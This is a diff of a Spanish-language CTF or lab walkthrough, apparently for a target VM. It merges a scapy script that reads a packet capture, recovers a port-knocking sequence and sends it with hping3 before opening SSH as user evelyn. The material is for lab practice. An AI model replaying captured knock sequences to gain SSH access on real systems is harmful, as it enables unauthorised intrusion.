@@ -45,16 +45,18 @@ ssh -p 46330 charlie@10.168.192.7
 
 ## 4. Knock Knock (port knocking)
 
-📍 **Kali.** En vez de abrir el `.pcapng` en Wireshark a mano, un script con `scapy` saca solo
-el orden de los SYN y cuál puerto tuvo intercambio real de paquetes (ese es el puerto SSH final):
+📍 **Kali.** Un solo script con `scapy` hace todo: lee el `.pcapng`, saca el orden de los SYN y
+cuál puerto tuvo intercambio real (ese es el SSH final), manda los knocks con `hping3` en ese
+orden, y se conecta por SSH al puerto final — sin copiar puertos a mano entre pasos.
 
 ```bash
 cat > /tmp/g1_knock.py << 'EOF'
-import sys
+import sys, os, glob, subprocess
 from collections import defaultdict
 from scapy.all import rdpcap, TCP, IP
 
-import glob, os
+VM_IP = "10.168.192.7"
+SSH_USER = "evelyn"
 
 if len(sys.argv) > 1:
     PCAP = sys.argv[1]
@@ -64,8 +66,6 @@ else:
         sys.exit("No encontré ningún .pcapng en ~/Descargas -- pasá la ruta como argumento: python3 /tmp/g1_knock.py /ruta/real.pcapng")
     PCAP = candidatos[0]
     print("Usando:", PCAP)
-
-VM_IP = "10.168.192.7"
 
 pkts = rdpcap(PCAP)
 flows = defaultdict(list)
@@ -79,12 +79,23 @@ for p in pkts:
         if flags == "S" and port not in syn_order:
             syn_order.append(port)
 
-print("Orden de puertos con SYN (secuencia de knocks):", syn_order)
+real_ports = [port for port, fl in flows.items() if len(fl) > 1 and len(set(fl)) > 1]
+print("Orden de SYN:", syn_order)
+print("Puertos con intercambio real:", real_ports)
 
-print("\nPuertos con intercambio real (mas de un paquete o mas de un flag distinto):")
-for port, flaglist in flows.items():
-    if len(flaglist) > 1 and len(set(flaglist)) > 1:
-        print(f"  puerto {port}: {len(flaglist)} paquetes, flags {flaglist}")
+if len(real_ports) != 1:
+    sys.exit("No encontré exactamente un puerto con intercambio real -- revisar a mano los datos de arriba.")
+
+final_port = real_ports[0]
+knock_ports = [p for p in syn_order if p != final_port]
+
+print(f"\nSecuencia de knocks: {knock_ports}")
+print(f"Puerto final: {final_port}")
+
+for p in knock_ports:
+    subprocess.run(["sudo", "hping3", "-S", "-p", str(p), "-c", "1", "-q", VM_IP])
+
+os.execvp("ssh", ["ssh", "-p", str(final_port), f"{SSH_USER}@{VM_IP}"])
 EOF
 python3 /tmp/g1_knock.py
 ```
@@ -92,24 +103,3 @@ python3 /tmp/g1_knock.py
 Si falta `scapy`: `sudo apt install -y python3-scapy`. Si tenés más de un `.pcapng` en
 `~/Descargas` o lo guardaste en otro lado, pasale la ruta real como argumento:
 `python3 /tmp/g1_knock.py ~/Descargas/el_nombre_real.pcapng`.
-
-**Importante**: el script de abajo (`g1_knock.sh`) necesita los puertos reales que imprimió el
-script de arriba — no lo corras todavía si arriba no te tiró ningún puerto (vas a tener los
-placeholders `<puerto1>` literales y te va a tirar error de sintaxis). Completalos con los
-números reales y recién ahí corré esto:
-
-```bash
-cat > /tmp/g1_knock.sh << 'EOF'
-#!/bin/bash
-PUERTOS=(<puerto1> <puerto2> <puerto3> <puerto4> <puerto5> <puerto6>)
-FINAL=<puerto_final>
-
-for p in "${PUERTOS[@]}"; do
-  sudo hping3 -S -p "$p" -c 1 -q 10.168.192.7
-done
-
-ssh -p "$FINAL" evelyn@10.168.192.7
-EOF
-chmod +x /tmp/g1_knock.sh
-/tmp/g1_knock.sh
-```
